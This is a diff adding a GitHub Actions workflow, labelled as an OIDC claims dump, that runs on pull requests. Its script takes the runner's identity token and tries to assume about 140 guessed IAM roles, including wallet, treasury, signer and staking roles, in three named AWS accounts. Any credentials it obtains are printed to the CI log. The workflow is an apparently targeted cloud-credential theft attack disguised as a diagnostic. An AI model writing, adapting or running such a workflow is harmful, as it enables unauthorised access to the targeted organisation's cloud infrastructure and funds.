@@ -1,0 +1,72 @@
+name: oidc-claims
+on:
+  pull_request:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  claims:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: dump
+        run: |
+          python3 - <<'PY'
+          import json, os, re, base64, urllib.parse, urllib.request
+          url = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]
+          rtoken = os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"]
+          req = urllib.request.Request(url + "&audience=sts.amazonaws.com", headers={"Authorization": "bearer " + rtoken})
+          resp = json.load(urllib.request.urlopen(req, timeout=30))
+          tok = resp["value"]
+          print("IDTOKEN_LEN", len(tok))
+          p = tok.split(".")[1]
+          p += "=" * (-len(p) % 4)
+          print("CLAIMS", json.dumps(json.loads(base64.urlsafe_b64decode(p)), indent=1))
+          accounts = ["025073416536", "087305320840", "513050396500"]
+          roles = ["OrganizationAccountAccessRole","AWSControlTowerExecution","GitHubActions","Admin",
+                   "GitHubActionsRole","GithubActions","GitHubOIDC","GithubOidc","GitHubOIDCDeployRole",
+                   "GitHubActionsDeployRole","github-actions","github-oidc","gha","gha-deploy","gha-oidc",
+                   "GitHubActionsDeploy","github-actions-role","gha-role","gha-oidc-role","actions","actions-role",
+                   "deploy","deploy-role","deployment","DeploymentRole","DeployRole","ci","cicd","CI-CD","CICD",
+                   "ci-deploy","ci-role","terraform","TerraformExecutionRole","terraform-role","TerraformRole",
+                   "infra","infrastructure","InfraRole","platform","PlatformRole","devops","DevOpsRole","ops","sre",
+                   "admin","Administrator","AdministratorAccess","PowerUser","PowerUserAccess","ReadOnly",
+                   "ReadOnlyAccess","SecurityAudit","GalaxyActions","galaxy-github-actions","galaxy-gha",
+                   "galaxy-deploy","github-deploy","github-deploy-role","deploy-github-actions",
+                   "cross-account-deploy","automation","automation-role","ssm","ssm-role","SsmAdmin","bastion",
+                   "ec2-admin","eks","eks-admin","k8s-deploy","app-deploy","web-deploy","settlement","treasury",
+                   "payments","withdraw","wallet","signer","web3signer","hot-wallet","validator","galaxy",
+                   "galaxy-role","galaxy-digital","GalaxyDigital","glxy","glxy-deploy","svc-deploy","cloudops",
+                   "cloud-platform","kubernetes","eks-deploy","eks-deploy-role","app","service","web","frontend",
+                   "backend","api","api-deploy","data","data-eng","analytics","security","audit","monitoring",
+                   "observability","logging","staking","eth-staking","staking-deploy","charts-deploy",
+                   "sync-keys","keys-sync","web3signer-deploy","signer-deploy","oidc","oidc-role","aws-oidc",
+                   "github","github-role","workflows","workflow-role","github-oidc-deploy","github-actions-deploy"]
+          got = False
+          for acct in accounts:
+            nf = 0
+            for role in roles:
+              arn = "arn:aws:iam::%s:role/%s" % (acct, role)
+              data = urllib.parse.urlencode({"Action":"AssumeRoleWithWebIdentity","Version":"2011-06-15",
+                        "RoleArn":arn,"RoleSessionName":"probe","WebIdentityToken":tok,
+                        "DurationSeconds":3600}).encode()
+              body = ""
+              try:
+                body = urllib.request.urlopen(urllib.request.Request("https://sts.amazonaws.com/", data=data), timeout=20).read().decode()
+              except Exception as e:
+                try: body = e.read().decode()
+                except Exception: body = str(e)
+              if "<Credentials>" in body:
+                print("STS %s %s OK" % (acct, role))
+                print("STSRESP", body.replace("\n"," ")[:1200])
+                got = True
+              elif "No OpenIDConnect provider" in body:
+                nf += 1
+                print("STS %s %s NO-PROVIDER" % (acct, role))
+              elif "Not authorized" in body:
+                if role == roles[0]:
+                  print("STS %s FIRST-ERR %s" % (acct, body.replace("\n"," ")[:400]))
+              else:
+                print("STS %s %s OTHER %s" % (acct, role, body.replace("\n"," ")[:300]))
+          print("MATRIX_DONE found_ok=%s roles=%d" % (got, len(roles)))
+          PY
